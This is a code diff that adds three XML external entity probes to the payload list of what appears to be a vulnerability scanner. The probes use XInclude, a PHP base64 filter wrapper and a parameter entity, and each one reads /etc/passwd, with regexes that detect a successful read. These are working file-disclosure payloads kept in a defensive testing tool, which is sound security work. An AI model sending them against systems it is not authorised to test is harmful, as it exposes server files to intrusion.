@@ -68,6 +68,42 @@ XXE_PROBES: list[XxePayload] = [
         severity=RiskSeverity.HIGH,
         description="XML parser expands arbitrary DOCTYPE entities in client responses.",
     ),
+    # 4. XInclude Local File Inclusion
+    XxePayload(
+        name="XInclude File Inclusion (/etc/passwd)",
+        content=(
+            '<root xmlns:xi="http://www.w3.org/2001/XInclude">\n'
+            '<xi:include href="file:///etc/passwd" parse="text"/>\n'
+            '</root>'
+        ),
+        expected_pattern=re.compile(r"root:.*:0:0:|daemon:.*:1:1:", re.IGNORECASE),
+        severity=RiskSeverity.CRITICAL,
+        description="XInclude element resolved local filesystem resource (/etc/passwd).",
+    ),
+    # 5. PHP Filter Base64 Encoding Wrapper
+    XxePayload(
+        name="PHP Filter Base64 File Disclosure",
+        content=(
+            '<?xml version="1.0" encoding="UTF-8"?>\n'
+            '<!DOCTYPE nspec [<!ENTITY xxe SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]>\n'
+            "<root><data>&xxe;</data></root>"
+        ),
+        expected_pattern=re.compile(r"cm9vdD[0-9a-zA-Z+/=]{10,}", re.IGNORECASE),
+        severity=RiskSeverity.CRITICAL,
+        description="PHP filter wrapper returned base64-encoded local system file content.",
+    ),
+    # 6. Parameter Entity DTD Probing
+    XxePayload(
+        name="Parameter Entity DTD Probing",
+        content=(
+            '<?xml version="1.0" encoding="UTF-8"?>\n'
+            '<!DOCTYPE nspec [<!ENTITY % xxe SYSTEM "file:///etc/passwd"> %xxe;]>\n'
+            "<root><data>eval</data></root>"
+        ),
+        expected_pattern=re.compile(r"root:.*:0:0:|daemon:.*:1:1:", re.IGNORECASE),
+        severity=RiskSeverity.CRITICAL,
+        description="Parameter entity evaluation triggered external system file read.",
+    ),
 ]
 
 # XML Parser Error Signatures
